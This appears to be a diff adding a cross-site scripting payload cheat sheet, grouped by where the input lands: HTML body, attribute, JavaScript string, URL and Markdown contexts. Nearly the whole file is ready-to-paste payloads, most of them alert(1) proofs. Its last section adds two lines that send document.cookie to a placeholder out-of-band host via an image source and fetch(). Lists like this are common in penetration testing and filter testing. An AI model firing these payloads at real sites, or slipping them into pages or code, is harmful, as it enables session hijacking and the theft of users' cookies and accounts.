@@ -1,0 +1,51 @@
+# XSS — basic payloads by context. Replace ALERT marker as needed.
+# Pick by WHERE your input lands (view source to find the context).
+
+## --- HTML body context (input between tags) ---
+<script>alert(1)</script>
+<img src=x onerror=alert(1)>
+<svg onload=alert(1)>
+<svg/onload=alert(1)>
+<body onload=alert(1)>
+<iframe src="javascript:alert(1)">
+<details open ontoggle=alert(1)>
+<marquee onstart=alert(1)>
+<video><source onerror=alert(1)>
+<audio src=x onerror=alert(1)>
+<input autofocus onfocus=alert(1)>
+<select autofocus onfocus=alert(1)>
+<textarea autofocus onfocus=alert(1)>
+<keygen autofocus onfocus=alert(1)>
+
+## --- Attribute context (input inside an HTML attribute value) ---
+# break out of the attribute, then inject an event handler
+"><script>alert(1)</script>
+"><img src=x onerror=alert(1)>
+" onmouseover=alert(1) x="
+" autofocus onfocus=alert(1) x="
+'><svg onload=alert(1)>
+`><svg onload=alert(1)>
+
+## --- JavaScript string context (input inside a <script> string) ---
+';alert(1)//
+";alert(1)//
+</script><script>alert(1)</script>
+'-alert(1)-'
+"-alert(1)-"
+\';alert(1)//
+${alert(1)}
+
+## --- URL / href / src context ---
+javascript:alert(1)
+javascript:alert(1)//
+java\tscript:alert(1)
+data:text/html,<script>alert(1)</script>
+data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==
+
+## --- Markdown / rich text contexts ---
+[xss](javascript:alert(1))
+![xss](javascript:alert(1))
+
+## --- Tiny exfil proof instead of alert (shows impact) ---
+<script>new Image().src='//YOUR-OOB/'+document.cookie</script>
+<img src=x onerror="fetch('//YOUR-OOB/?c='+document.cookie)">
